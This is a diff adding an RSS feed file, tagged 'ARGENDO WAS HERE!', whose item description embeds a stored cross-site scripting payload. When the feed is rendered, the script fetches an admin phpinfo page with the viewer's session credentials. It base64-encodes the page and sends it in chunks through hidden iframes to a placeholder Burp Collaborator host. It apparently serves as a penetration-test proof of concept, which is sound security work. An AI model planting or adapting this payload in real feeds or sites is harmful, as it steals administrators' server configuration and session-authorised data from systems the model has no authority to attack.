@@ -1,0 +1,50 @@
+<?xml version="1.0"?>
+<rss version="2.0">
+  <channel>
+    <title>ARGENDO</title>
+    <link>https://t.me/iamargendo</link>
+    <description>test</description>
+    <item>
+      <title>ARGENDO WAS HERE!</title>
+      <link>https://t.me/iamargendo</link>
+      <description><![CDATA[
+      <script>
+      (function() {
+        let ping = document.createElement('iframe');
+        ping.style.display = 'none';
+        ping.src = 'https://BURP-COLLABORATOR/?stage=start';
+        document.body.appendChild(ping);
+
+        // phpinfo exfil
+        fetch('/admin/config/phpInfo/', { credentials: 'include' })
+          .then(r => r.text())
+          .then(d => {
+            function toBase64Unicode(str) {
+              return btoa(unescape(encodeURIComponent(str)));
+            }
+
+            let b64 = toBase64Unicode(d);
+            let chunkSize = 1000;
+            let totalChunks = Math.ceil(b64.length / chunkSize);
+
+            for (let i = 0; i < totalChunks; i++) {
+              let chunk = b64.slice(i * chunkSize, (i + 1) * chunkSize);
+              let iframe = document.createElement('iframe');
+              iframe.style.display = 'none';
+              iframe.src = `https://BURP-COLLABORATOR/?chunk=${i}&data=${encodeURIComponent(chunk)}`;
+              document.body.appendChild(iframe);
+            }
+          })
+          .catch(e => {
+            let errIframe = document.createElement('iframe');
+            errIframe.style.display = 'none';
+            errIframe.src = 'https://BURP-COLLABORATOR/?error=' + encodeURIComponent(e.message);
+            document.body.appendChild(errIframe);
+          });
+      })();
+      </script>
+      ]]></description>
+      <pubDate>Mon, 15 Jul 2025 12:00:00 GMT</pubDate>
+    </item>
+  </channel>
+</rss>
